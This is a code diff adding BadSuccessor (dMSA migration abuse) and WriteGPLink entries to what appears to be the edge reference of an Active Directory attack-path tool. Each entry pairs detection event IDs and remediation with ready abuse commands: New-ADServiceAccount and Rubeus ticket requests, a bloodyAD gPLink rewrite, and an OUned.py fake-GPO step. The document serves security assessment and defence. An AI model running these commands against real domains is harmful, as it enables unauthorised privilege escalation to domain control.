@@ -387,6 +387,24 @@ export const EDGE_INTEL = {
     references: ["BloodHound CE Edge: ReadGMSAPassword"]
   },
 
+  BadSuccessor: {
+    category: "Privilege Escalation",
+    mitre: "T1098 / T1558 (dMSA Migration Abuse, BadSuccessor)",
+    summary: "From a principal: it can create a delegated managed service account (dMSA) in an OU, or rewrite an existing dMSA, while a Windows Server 2025 DC is not confirmed patched for CVE-2025-53779 and a KDS root key exists, so the dMSA can inherit any account's privileges. From a dMSA: its msDS-ManagedAccountPrecededByLink names this account and the link is honoured, so the dMSA's tickets carry this account's privileges.",
+    linuxAbuse: ({ srcSam, dom, dc }) =>
+      `# impacket 0.13+ ships examples/badsuccessor.py; check its --help for the exact flags\n` +
+      `# 1. as ${srcSam}@${dom}, create a dMSA in the writable OU on ${dc}\n` +
+      `# 2. set msDS-ManagedAccountPrecededByLink=<target DN> and msDS-DelegatedMSAState=2\n` +
+      `# 3. request a service ticket for the dMSA; its PAC carries the target's groups`,
+    windowsAbuse: ({ dom }) =>
+      `New-ADServiceAccount -Name kad_dmsa -DNSHostName kad_dmsa.${dom} -CreateDelegatedServiceAccount -Path '<OU DN>'\n` +
+      `Set-ADServiceAccount kad_dmsa -Replace @{'msDS-ManagedAccountPrecededByLink'='<target DN>';'msDS-DelegatedMSAState'=2}\n` +
+      `Rubeus.exe asktgs /targetuser:kad_dmsa$ /service:krbtgt/${dom} /dmsa /opsec /ptt /nowrap /ticket:<TGT>`,
+    opsec: "dMSA creation (Event ID 5137) and attribute changes (Event ID 5136 on msDS-ManagedAccountPrecededByLink / msDS-DelegatedMSAState), then a TGS for the dMSA (Event ID 4769).",
+    remediation: "Patch every Windows Server 2025 DC (CVE-2025-53779), remove CreateChild/control rights on OUs from non-Tier-0 principals, and delete rogue dMSAs.",
+    references: ["Akamai: BadSuccessor (2025)", "Akamai: BadSuccessor patch analysis (CVE-2025-53779)", "SpecterOps: Understanding and mitigating BadSuccessor"]
+  },
+
   ReadLAPSPassword: {
     category: "Credential Access",
     mitre: "T1555 (LAPS Cleartext Password Read)",
@@ -623,6 +641,21 @@ export const EDGE_INTEL = {
     opsec: "Modifies SYSVOL GPT.ini & AD gPCFunctionalityVersion (Event ID 5136) followed by Group Policy execution on endpoints.",
     remediation: "Restrict GPO edit permissions strictly to Tier-0 administrators and enforce Protected OUs.",
     references: ["BloodHound CE Edge: GPLink", "MITRE ATT&CK T1484.001"]
+  },
+
+  WriteGPLink: {
+    category: "Group Policy",
+    mitre: "T1484.001 (Group Policy Modification)",
+    summary: "Principal can change the gPLink attribute of the target OU, domain root or AD site, so it can link a GPO it controls (or a fake GPO served from its own LDAP/SMB server, OUned-style). The linked GPO then runs on every computer and user in scope; on the domain root, the Domain Controllers OU or a site that holds a DC, that is Tier-0.",
+    linuxAbuse: ({ srcSam, tgtName, dom }) =>
+      `# Link an attacker-controlled GPO to the target container
+bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host <dc> set object '${stripDomain(tgtName)}' gPLink -v '[LDAP://cn={<GPO_GUID>},cn=policies,cn=system,<domain_dn>;0]'
+# No GPO of your own: OUned.py --config config.ini (fake GPO on an attacker LDAP/SMB server)`,
+    windowsAbuse: ({ tgtName }) =>
+      `New-GPLink -Name '<your GPO>' -Target '${stripDomain(tgtName)}'`,
+    opsec: "gPLink change on the container (Event ID 5136), then Group Policy processing on every object in scope fetching the linked GPO.",
+    remediation: "Remove 'Manage Group Policy links' (write gPLink) and generic write rights on the container from non-Tier-0 principals.",
+    references: ["BloodHound CE Edge: WriteGPLink", "Synacktiv: OUned.py", "MITRE ATT&CK T1484.001"]
   },
 
   Contains: {
